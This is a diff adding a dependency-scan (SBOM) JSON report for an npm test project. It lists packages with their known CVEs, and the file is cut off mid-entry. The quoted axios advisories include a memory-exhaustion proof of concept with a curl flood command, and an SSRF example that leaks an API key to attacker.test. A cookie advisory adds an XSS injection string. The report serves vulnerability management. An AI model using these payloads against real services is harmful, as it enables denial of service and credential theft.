@@ -1,0 +1,3208 @@
+{
+    "sbom_details": {
+        "name": "/Users/jromero/Fluid/universe/fixes/npm_vuln/v2",
+        "version": null,
+        "timestamp": "2025-11-10T14:38:59.247375+00:00",
+        "tool": "Fluid-Labels",
+        "organization": "Fluid attacks"
+    },
+    "packages": [
+        {
+            "id": "65ae7b67d282a395650b7012d20928912dd1ebbacc449c0f97d8e4b1481d999d",
+            "name": "test-vulnerabilities",
+            "version": "1.0.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 7,
+                    "layer": null,
+                    "dependency_type": "DIRECT",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "8ce3aa962841b4f8"
+                },
+                {
+                    "path": "package.json",
+                    "line": 1,
+                    "layer": null,
+                    "dependency_type": "DIRECT",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "7ec53e0effaa5b1e"
+                }
+            ],
+            "licenses": [],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/test-vulnerabilities@1.0.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": null,
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "84d8c96e76f5afb5b048321b248f1bc8bfaf95546a96638ef84920c0b88e04b5",
+            "name": "accepts",
+            "version": "1.3.8",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 18,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "daeba322735ba371"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/accepts@1.3.8",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.3.8",
+                "latest_version_created_at": "2022-02-02T23:52:08.772Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/accepts/-/accepts-1.3.8.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "3d802d8536b69b654ac6ebd20f70cf0bf1b2f94fac380d4b02e4fc9a4991bafc3e34009269e5c443e34771517bace365eaa71ac55dd4b9e9b06b093eefe4892f"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "65972b32d56b8dac8ca18994d8b56fde7338dff031be8aadc28dcb42ba987202",
+            "name": "array-flatten",
+            "version": "1.1.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 31,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "8256c54565890ad8"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/array-flatten@1.1.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "3.0.0",
+                "latest_version_created_at": "2019-11-21T05:14:39.925Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/array-flatten/-/array-flatten-1.1.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "3c254042cc167a6bba51dc6c0c5157ffe815798a8a0287770f75159bdd631f0ca782e3b002f60f871f2736533ef8da9170ae82c71a5469f8e684874a88789baa"
+                    }
+                },
+                "authors": "Blake Embrey <hello@blakeembrey.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "eeb789edf08bb8b2ae02c323b7e350102ad2e028719268198d5dcb6b225febec",
+            "name": "axios",
+            "version": "0.21.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 37,
+                    "layer": null,
+                    "dependency_type": "DIRECT",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "408257d7fe3c2f6e"
+                },
+                {
+                    "path": "package.json",
+                    "line": 7,
+                    "layer": null,
+                    "dependency_type": "DIRECT",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "cddf1bcec5cd9b8f"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/axios@0.21.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.13.2",
+                "latest_version_created_at": "2025-11-04T20:01:20.058Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/axios/-/axios-0.21.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "74a422447c460fd3cf44850d216bd984f4cfa65d6b7ff3b14d82aca8a5038c1c18ca54ef57b4a348725bf6b6ad7f2ccceb009d2c23982f3b3bdeaa60e5ce2218"
+                    }
+                },
+                "authors": "Matt Zabriskie"
+            },
+            "safe_versions": [
+                "0.30.2",
+                "1.12.0"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:axios:0.21.1:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "Axios is vulnerable to DoS attack through lack of data size check\n## Summary\n\nWhen Axios runs on Node.js and is given a URL with the `data:` scheme, it does not perform HTTP. Instead, its Node http adapter decodes the entire payload into memory (`Buffer`/`Blob`) and returns a synthetic 200 response.\nThis path ignores `maxContentLength` / `maxBodyLength` (which only protect HTTP responses), so an attacker can supply a very large `data:` URI and cause the process to allocate unbounded memory and crash (DoS), even if the caller requested `responseType: 'stream'`.\n\n## Details\n\nThe Node adapter (`lib/adapters/http.js`) supports the `data:` scheme. When `axios` encounters a request whose URL starts with `data:`, it does not perform an HTTP request. Instead, it calls `fromDataURI()` to decode the Base64 payload into a Buffer or Blob.\n\nRelevant code from [`[httpAdapter](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/adapters/http.js#L231)`](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/adapters/http.js#L231):\n\n```js\nconst fullPath = buildFullPath(config.baseURL, config.url, config.allowAbsoluteUrls);\nconst parsed = new URL(fullPath, platform.hasBrowserEnv ? platform.origin : undefined);\nconst protocol = parsed.protocol || supportedProtocols[0];\n\nif (protocol === 'data:') {\n  let convertedData;\n  if (method !== 'GET') {\n    return settle(resolve, reject, { status: 405, ... });\n  }\n  convertedData = fromDataURI(config.url, responseType === 'blob', {\n    Blob: config.env && config.env.Blob\n  });\n  return settle(resolve, reject, { data: convertedData, status: 200, ... });\n}\n```\n\nThe decoder is in [`[lib/helpers/fromDataURI.js](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/helpers/fromDataURI.js#L27)`](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/helpers/fromDataURI.js#L27):\n\n```js\nexport default function fromDataURI(uri, asBlob, options) {\n  ...\n  if (protocol === 'data') {\n    uri = protocol.length ? uri.slice(protocol.length + 1) : uri;\n    const match = DATA_URL_PATTERN.exec(uri);\n    ...\n    const body = match[3];\n    const buffer = Buffer.from(decodeURIComponent(body), isBase64 ? 'base64' : 'utf8');\n    if (asBlob) { return new _Blob([buffer], {type: mime}); }\n    return buffer;\n  }\n  throw new AxiosError('Unsupported protocol ' + protocol, ...);\n}\n```\n\n* The function decodes the entire Base64 payload into a Buffer with no size limits or sanity checks.\n* It does **not** honour `config.maxContentLength` or `config.maxBodyLength`, which only apply to HTTP streams.\n* As a result, a `data:` URI of arbitrary size can cause the Node process to allocate the entire content into memory.\n\nIn comparison, normal HTTP responses are monitored for size, the HTTP adapter accumulates the response into a buffer and will reject when `totalResponseBytes` exceeds [`[maxContentLength](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/adapters/http.js#L550)`](https://github.com/axios/axios/blob/c959ff29013a3bc90cde3ac7ea2d9a3f9c08974b/lib/adapters/http.js#L550). No such check occurs for `data:` URIs.\n\n\n## PoC\n\n```js\nconst axios = require('axios');\n\nasync function main() {\n  // this example decodes ~120 MB\n  const base64Size = 160_000_000; // 120 MB after decoding\n  const base64 = 'A'.repeat(base64Size);\n  const uri = 'data:application/octet-stream;base64,' + base64;\n\n  console.log('Generating URI with base64 length:', base64.length);\n  const response = await axios.get(uri, {\n    responseType: 'arraybuffer'\n  });\n\n  console.log('Received bytes:', response.data.length);\n}\n\nmain().catch(err => {\n  console.error('Error:', err.message);\n});\n```\n\nRun with limited heap to force a crash:\n\n```bash\nnode --max-old-space-size=100 poc.js\n```\n\nSince Node heap is capped at 100 MB, the process terminates with an out-of-memory error:\n\n```\n<--- Last few GCs --->\n\u2026\nFATAL ERROR: Reached heap limit Allocation failed - JavaScript heap out of memory\n1: 0x\u2026 node::Abort() \u2026\n\u2026\n```\n\nMini Real App PoC:\nA small link-preview service that uses axios streaming, keep-alive agents, timeouts, and a JSON body. It allows data: URLs which axios fully ignore `maxContentLength `, `maxBodyLength` and decodes into memory on Node before streaming enabling DoS.\n\n```js\nimport express from \"express\";\nimport morgan from \"morgan\";\nimport axios from \"axios\";\nimport http from \"node:http\";\nimport https from \"node:https\";\nimport { PassThrough } from \"node:stream\";\n\nconst keepAlive = true;\nconst httpAgent = new http.Agent({ keepAlive, maxSockets: 100 });\nconst httpsAgent = new https.Agent({ keepAlive, maxSockets: 100 });\nconst axiosClient = axios.create({\n  timeout: 10000,\n  maxRedirects: 5,\n  httpAgent, httpsAgent,\n  headers: { \"User-Agent\": \"axios-poc-link-preview/0.1 (+node)\" },\n  validateStatus: c => c >= 200 && c < 400\n});\n\nconst app = express();\nconst PORT = Number(process.env.PORT || 8081);\nconst BODY_LIMIT = process.env.MAX_CLIENT_BODY || \"50mb\";\n\napp.use(express.json({ limit: BODY_LIMIT }));\napp.use(morgan(\"combined\"));\n\napp.get(\"/healthz\", (req,res)=>res.send(\"ok\"));\n\n/**\n * POST /preview { \"url\": \"<http|https|data URL>\" }\n * Uses axios streaming but if url is data:, axios fully decodes into memory first (DoS vector).\n */\n\napp.post(\"/preview\", async (req, res) => {\n  const url = req.body?.url;\n  if (!url) return res.status(400).json({ error: \"missing url\" });\n\n  let u;\n  try { u = new URL(String(url)); } catch { return res.status(400).json({ error: \"invalid url\" }); }\n\n  // Developer allows using data:// in the allowlist\n  const allowed = new Set([\"http:\", \"https:\", \"data:\"]);\n  if (!allowed.has(u.protocol)) return res.status(400).json({ error: \"unsupported scheme\" });\n\n  const controller = new AbortController();\n  const onClose = () => controller.abort();\n  res.on(\"close\", onClose);\n\n  const before = process.memoryUsage().heapUsed;\n\n  try {\n    const r = await axiosClient.get(u.toString(), {\n      responseType: \"stream\",\n      maxContentLength: 8 * 1024, // Axios will ignore this for data:\n      maxBodyLength: 8 * 1024,    // Axios will ignore this for data:\n      signal: controller.signal\n    });\n\n    // stream only the first 64KB back\n    const cap = 64 * 1024;\n    let sent = 0;\n    const limiter = new PassThrough();\n    r.data.on(\"data\", (chunk) => {\n      if (sent + chunk.length > cap) { limiter.end(); r.data.destroy(); }\n      else { sent += chunk.length; limiter.write(chunk); }\n    });\n    r.data.on(\"end\", () => limiter.end());\n    r.data.on(\"error\", (e) => limiter.destroy(e));\n\n    const after = process.memoryUsage().heapUsed;\n    res.set(\"x-heap-increase-mb\", ((after - before)/1024/1024).toFixed(2));\n    limiter.pipe(res);\n  } catch (err) {\n    const after = process.memoryUsage().heapUsed;\n    res.set(\"x-heap-increase-mb\", ((after - before)/1024/1024).toFixed(2));\n    res.status(502).json({ error: String(err?.message || err) });\n  } finally {\n    res.off(\"close\", onClose);\n  }\n});\n\napp.listen(PORT, () => {\n  console.log(`axios-poc-link-preview listening on http://0.0.0.0:${PORT}`);\n  console.log(`Heap cap via NODE_OPTIONS, JSON limit via MAX_CLIENT_BODY (default ${BODY_LIMIT}).`);\n});\n```\nRun this app and send 3 post requests:\n```sh\nSIZE_MB=35 node -e 'const n=+process.env.SIZE_MB*1024*1024; const b=Buffer.alloc(n,65).toString(\"base64\"); process.stdout.write(JSON.stringify({url:\"data:application/octet-stream;base64,\"+b}))' \\\n| tee payload.json >/dev/null\nseq 1 3 | xargs -P3 -I{} curl -sS -X POST \"$URL\" -H 'Content-Type: application/json' --data-binary @payload.json -o /dev/null```\n```\n\n---\n\n## Suggestions\n\n1. **Enforce size limits**\n   For `protocol === 'data:'`, inspect the length of the Base64 payload before decoding. If `config.maxContentLength` or `config.maxBodyLength` is set, reject URIs whose payload exceeds the limit.\n\n2. **Stream decoding**\n   Instead of decoding the entire payload in one `Buffer.from` call, decode the Base64 string in chunks using a streaming Base64 decoder. This would allow the application to process the data incrementally and abort if it grows too large.",
+                    "epss": 0.00025,
+                    "id": "CVE-2025-58754",
+                    "namespace": "npm",
+                    "percentile": 0.05412,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/09/GHSA-4hjh-wcwx-xvwj/GHSA-4hjh-wcwx-xvwj.json"
+                    ],
+                    "version_constraint": ">=1.0.0 <1.12.0 || >=0 <0.30.2",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "1.12.0",
+                        "0.30.2"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "0.30.2",
+                        "upgrade_type": "minor",
+                        "breaking_change": false,
+                        "closest_safe_version": "0.30.2"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-770"
+                    ],
+                    "cve_finding": "F002",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                },
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:axios:0.21.1:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "axios Requests Vulnerable To Possible SSRF and Credential Leakage via Absolute URL\n### Summary\n\nA previously reported issue in axios demonstrated that using protocol-relative URLs could lead to SSRF (Server-Side Request Forgery).\nReference: axios/axios#6463\n\nA similar problem that occurs when passing absolute URLs rather than protocol-relative URLs to axios has been identified. Even if \u2060`baseURL` is set, axios sends the request to the specified absolute URL, potentially causing SSRF and credential leakage. This issue impacts both server-side and client-side usage of axios.\n\n### Details\n\nConsider the following code snippet:\n\n```js\nimport axios from \"axios\";\n\nconst internalAPIClient = axios.create({\n  baseURL: \"http://example.test/api/v1/users/\",\n  headers: {\n    \"X-API-KEY\": \"1234567890\",\n  },\n});\n\n// const userId = \"123\";\nconst userId = \"http://attacker.test/\";\n\nawait internalAPIClient.get(userId); // SSRF\n```\n\nIn this example, the request is sent to `http://attacker.test/` instead of the `baseURL`. As a result, the domain owner of `attacker.test` would receive the `X-API-KEY` included in the request headers.\n\nIt is recommended that:\n\n-\tWhen `baseURL` is set, passing an absolute URL such as `http://attacker.test/` to `get()` should not ignore `baseURL`.\n-\tBefore sending the HTTP request (after combining the `baseURL` with the user-provided parameter), axios should verify that the resulting URL still begins with the expected `baseURL`.\n\n### PoC\n\nFollow the steps below to reproduce the issue:\n\n1.\tSet up two simple HTTP servers:\n\n```\nmkdir /tmp/server1 /tmp/server2\necho \"this is server1\" > /tmp/server1/index.html \necho \"this is server2\" > /tmp/server2/index.html\npython -m http.server -d /tmp/server1 10001 &\npython -m http.server -d /tmp/server2 10002 &\n```\n\n\n2.\tCreate a script (e.g., main.js):\n\n```js\nimport axios from \"axios\";\nconst client = axios.create({ baseURL: \"http://localhost:10001/\" });\nconst response = await client.get(\"http://localhost:10002/\");\nconsole.log(response.data);\n```\n\n3.\tRun the script:\n\n```\n$ node main.js\nthis is server2\n```\n\nEven though `baseURL` is set to `http://localhost:10001/`, axios sends the request to `http://localhost:10002/`.\n\n### Impact\n\n-\tCredential Leakage: Sensitive API keys or credentials (configured in axios) may be exposed to unintended third-party hosts if an absolute URL is passed.\n-\tSSRF (Server-Side Request Forgery): Attackers can send requests to other internal hosts on the network where the axios program is running.\n-\tAffected Users: Software that uses `baseURL` and does not validate path parameters is affected by this issue.",
+                    "epss": 0.00045,
+                    "id": "CVE-2025-27152",
+                    "namespace": "npm",
+                    "percentile": 0.13596,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2025/03/GHSA-jr5f-v2jv-69x6/GHSA-jr5f-v2jv-69x6.json"
+                    ],
+                    "version_constraint": ">=1.0.0 <1.8.2 || >=0 <0.30.0",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "1.8.2",
+                        "0.30.0"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "0.30.0",
+                        "upgrade_type": "minor",
+                        "breaking_change": false,
+                        "closest_safe_version": "0.30.2"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-918"
+                    ],
+                    "cve_finding": "F100",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                },
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:axios:0.21.1:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "Axios Cross-Site Request Forgery Vulnerability\nAn issue discovered in Axios 0.8.1 through 1.5.1 inadvertently reveals the confidential XSRF-TOKEN stored in cookies by including it in the HTTP header X-XSRF-TOKEN for every request made to any host allowing attackers to view sensitive information.",
+                    "epss": 0.00106,
+                    "id": "CVE-2023-45857",
+                    "namespace": "npm",
+                    "percentile": 0.29314,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2023/11/GHSA-wf5p-g6vw-rhxx/GHSA-wf5p-g6vw-rhxx.json"
+                    ],
+                    "version_constraint": ">=1.0.0 <1.6.0 || >=0.8.1 <0.28.0",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "1.6.0",
+                        "0.28.0"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "0.28.0",
+                        "upgrade_type": "minor",
+                        "breaking_change": false,
+                        "closest_safe_version": "0.30.2"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:H/VI:N/VA:N/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-352"
+                    ],
+                    "cve_finding": "F007",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                },
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:axios:0.21.1:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "axios Inefficient Regular Expression Complexity vulnerability\naxios before v0.21.2 is vulnerable to Inefficient Regular Expression Complexity.",
+                    "epss": 0.10012,
+                    "id": "CVE-2021-3749",
+                    "namespace": "npm",
+                    "percentile": 0.92725,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2021/09/GHSA-cph5-m8f7-6c5x/GHSA-cph5-m8f7-6c5x.json"
+                    ],
+                    "version_constraint": ">=0 <0.21.2",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "0.21.2"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "0.21.2",
+                        "upgrade_type": "patch",
+                        "breaking_change": false,
+                        "closest_safe_version": "0.30.2"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-1333",
+                        "CWE-400"
+                    ],
+                    "cve_finding": "F211",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "a9a14cacc8a21fd8855e20fa5ad5836bd85d272c92052e66c40de942acb55f50",
+            "name": "body-parser",
+            "version": "1.18.2",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 46,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "f4720b02f062d505"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/body-parser@1.18.2",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "2.2.0",
+                "latest_version_created_at": "2025-03-27T01:23:21.463Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/body-parser/-/body-parser-1.18.2.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "5c85e13e9b682c635cbc5cb23b38cd5c28c36086d88f88ae5ced1553d94cd1fde461d1b46abe7283b0bea487373b2a139595c3bb939ba4b4e64b60a0a7cf680e"
+                    }
+                },
+                "authors": null
+            },
+            "safe_versions": [
+                "1.20.3"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:body-parser:1.18.2:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "body-parser vulnerable to denial of service when url encoding is enabled\n### Impact\n\nbody-parser <1.20.3 is vulnerable to denial of service when url encoding is enabled. A malicious actor using a specially crafted payload could flood the server with a large number of requests, resulting in denial of service.\n\n### Patches\n\nthis issue is patched in 1.20.3\n\n### References\n",
+                    "epss": 0.02072,
+                    "id": "CVE-2024-45590",
+                    "namespace": "npm",
+                    "percentile": 0.83323,
+                    "severity": "Medium",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2024/09/GHSA-qwcr-r2fm-qrc7/GHSA-qwcr-r2fm-qrc7.json"
+                    ],
+                    "version_constraint": ">=0 <1.20.3",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "1.20.3"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "1.20.3",
+                        "upgrade_type": "minor",
+                        "breaking_change": false,
+                        "closest_safe_version": "1.20.3"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-405"
+                    ],
+                    "cve_finding": "F002",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "315a670b7660c3a38738c8d11dfea43c1f756c6226ea75e58ed2622519f8ab6b",
+            "name": "bytes",
+            "version": "3.0.0",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 67,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "31e0f9f53268ef8a"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/bytes@3.0.0",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "3.1.2",
+                "latest_version_created_at": "2022-01-28T05:02:37.661Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/bytes/-/bytes-3.0.0.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "a4c84e7c50cf8aff6de638c85e41e8b169a44b241bbec80454d933d044476ee2e1d93ffb8f832aaa9cf9db715ef0c558f3d282e9287f41f4b6b0cf928e014373"
+                    }
+                },
+                "authors": "TJ Holowaychuk <tj@vision-media.ca>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "35c3189fb18890fd41a1d078daba78b8cd16a962f92ab24986e88aca298917ff",
+            "name": "content-disposition",
+            "version": "0.5.2",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 76,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "f21a330136209ff8"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/content-disposition@0.5.2",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "0.5.4",
+                "latest_version_created_at": "2021-12-10T22:55:34.663Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/content-disposition/-/content-disposition-0.5.2.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "911191670ddb2e5148483060c13480d5330114de89e865837ae6e60c4dc017edfec972fc8535aff2be6b90b6ea6176384633e4fc4cc79c2948df341fd5c1661c"
+                    }
+                },
+                "authors": "Douglas Christopher Wilson <doug@somethingdoug.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "ea6a07ca7b34c8602941007783dc82352fd5750fa12e1df48678d0a921c7f013",
+            "name": "content-type",
+            "version": "1.0.5",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 85,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "92e5f4c2da265b19"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/content-type@1.0.5",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.0.5",
+                "latest_version_created_at": "2023-01-29T19:25:59.622Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/content-type/-/content-type-1.0.5.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "9d38ea7dc045122a4a7570afe180d05827e670b64a9bcd65745d29028a53bf2ac51956dc47a3ff54001de46ecdfb4b53afc42a894d2d15a743e852b836d27038"
+                    }
+                },
+                "authors": "Douglas Christopher Wilson <doug@somethingdoug.com>"
+            },
+            "safe_versions": [],
+            "advisories": []
+        },
+        {
+            "id": "8f3e030e627c50b38f59e25d6950a843c44fac626c48fa2cb8b0565a3881d58f",
+            "name": "cookie",
+            "version": "0.3.1",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 94,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "fcc72520b12fde55"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/cookie@0.3.1",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.0.2",
+                "latest_version_created_at": "2024-11-20T17:39:47.758Z",
+                "artifact": {
+                    "url": "https://registry.npmjs.org/cookie/-/cookie-0.3.1.tgz",
+                    "integrity": {
+                        "algorithm": "sha512",
+                        "value": "f8824e5f43aa9470acce8da6054abe4ab11b0a3eb0ecaa5f7eac7ad3361b3d315a3b8fb26204631f07193695af693ca50c7695ecf3e6047cd279c662321b4f83"
+                    }
+                },
+                "authors": "Roman Shtylman <shtylman@gmail.com>"
+            },
+            "safe_versions": [
+                "0.7.0"
+            ],
+            "advisories": [
+                {
+                    "cpes": [
+                        "cpe:2.3:a:*:cookie:0.3.1:*:*:npm:*:*:*:*"
+                    ],
+                    "description": "cookie accepts cookie name, path, and domain with out of bounds characters\n### Impact\n\nThe cookie name could be used to set other fields of the cookie, resulting in an unexpected cookie value. For example, `serialize(\"userName=<script>alert('XSS3')</script>; Max-Age=2592000; a\", value)` would result in `\"userName=<script>alert('XSS3')</script>; Max-Age=2592000; a=test\"`, setting `userName` cookie to `<script>` and ignoring `value`.\n\nA similar escape can be used for `path` and `domain`, which could be abused to alter other fields of the cookie.\n\n### Patches\n\nUpgrade to 0.7.0, which updates the validation for `name`, `path`, and `domain`.\n\n### Workarounds\n\nAvoid passing untrusted or arbitrary values for these fields, ensure they are set by the application instead of user input.\n\n### References\n\n* https://github.com/jshttp/cookie/pull/167",
+                    "epss": 0.00069,
+                    "id": "CVE-2024-47764",
+                    "namespace": "npm",
+                    "percentile": 0.21633,
+                    "severity": "Low",
+                    "urls": [
+                        "https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2024/10/GHSA-pxg6-pf52-xh8x/GHSA-pxg6-pf52-xh8x.json"
+                    ],
+                    "version_constraint": ">=0 <0.7.0",
+                    "platform_version": null,
+                    "fixed_versions": [
+                        "0.7.0"
+                    ],
+                    "fix_metadata": {
+                        "closest_fix_version": "0.7.0",
+                        "upgrade_type": "minor",
+                        "breaking_change": false,
+                        "closest_safe_version": "0.7.0"
+                    },
+                    "cvss4": "CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:N/VI:L/VA:N/SC:N/SI:N/SA:N/E:U",
+                    "cwe_ids": [
+                        "CWE-74"
+                    ],
+                    "cve_finding": "F184",
+                    "auto_approve": true,
+                    "upstream_package": null,
+                    "kev_catalog": false
+                }
+            ]
+        },
+        {
+            "id": "7aa2eea13ef33e6700f396a963dda52c08c3c811602282cf4391ec17d540be41",
+            "name": "cookie-signature",
+            "version": "1.0.6",
+            "locations": [
+                {
+                    "path": "package-lock.json",
+                    "line": 103,
+                    "layer": null,
+                    "dependency_type": "TRANSITIVE",
+                    "scope": "RUN",
+                    "reachable_cves": [],
+                    "location_id": "93154158e107c054"
+                }
+            ],
+            "licenses": [
+                "MIT"
+            ],
+            "type": "npm",
+            "language": "javascript",
+            "platform": "NPM",
+            "package_url": "pkg:npm/cookie-signature@1.0.6",
+            "found_by": "javascript-parse-package-lock",
+            "health_metadata": {
+                "latest_version": "1.2.2",
+                "latest_version_created_at": "2024-10-29T19:39:47.642Z",
+                "artifact": {
